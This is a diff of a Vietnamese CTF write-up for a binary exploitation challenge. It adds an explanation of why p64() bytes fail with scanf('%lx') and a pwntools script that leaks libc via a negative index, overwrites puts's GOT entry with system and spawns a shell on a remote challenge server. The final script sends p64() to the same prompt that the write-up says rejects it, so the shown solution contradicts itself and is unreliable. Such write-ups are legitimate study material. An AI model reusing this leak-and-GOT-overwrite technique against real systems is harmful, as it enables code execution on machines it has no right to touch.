@@ -66,11 +66,60 @@ p.sendlineafter(b'gia tri: ', hex(libc.sym['system']).encode())
 p.sendlineafter(b'lua chon> ',b'4')
 ```
 - Do đến lúc đầu khi ghi đè GOT hàm puts em gửi `p64(libc.sym[system])` nhưng lại gặp lỗi. Lúc đó em đổi sang cách in ra địa chỉ system, rồi copy và nhập từ bàn phím vào, sau đó chọn option 4 và tạo shell.
-- 
+- Lúc sau em mới nhớ ra `%lx` nhận vào ký tự hex, còn nếu dùng p64 thì nó sẽ tạo ra byte thô.
+- Ví dụ: p64(0xdeadbeef) thì nó sẽ tạo ra các byte `\xef\xbe\xad\xde\x00\x00\x00\x00`, mặc dù nhìn vào nó là byte dạng hex nhưng khi truyền vào stdin là số nguyên. Do đó mà scanf với `%lx` không nhận mà trả về giá trị 0.
+
+<img width="955" height="480" alt="Screenshot 2026-12-21 202626" src="https://github.com/user-attachments/assets/47630930-7e7f-4b29-a02b-a99a8b04d2b7" />
+
+- Em nhập vào p64 của địa chỉ system và đúng là scanf đã trả về 0 
+
+## Script 
+```py
+#!/usr/bin/env python3
+
+from pwn import *
+
+exe = ELF("./chall_patched",checksec=False)
+libc = ELF("./libc.so.6",checksec=False)
+ld = ELF("./ld-linux-x86-64.so.2",checksec=False)
+
+context.binary = exe
 
 
 
+if args.LOCAL:
+    p = process([exe.path])
+    if args.GDB:
+        gdb.attach(p,gdbscript='''
+            b*main+60
+            c
+            ''')
+else:
+    p = remote("62.171.183.36", 30017)
 
+p.sendlineafter(b'lua chon> ',b'2')
+p.sendlineafter(b'vi tri: ',b'-15')
+
+p.recvuntil(b'gia tri: ')
+
+libc_leak = int(p.recvline()[:-1],16)
+print(hex(libc_leak))
+libc.address = libc_leak - 0x60100
+
+p.sendlineafter(b'lua chon> ',b'3')
+p.sendlineafter(b'loi nhan: ',b'/bin/sh\0')
+
+
+p.sendlineafter(b'lua chon> ',b'1')
+p.sendlineafter(b'vi tri: ', b'-16')
+print(hex(libc.sym['system']))
+p.sendlineafter(b'gia tri: ', p64(libc.sym['system']))
+
+p.sendlineafter(b'lua chon> ',b'4')
+
+
+p.interactive()
+```
 
 
 
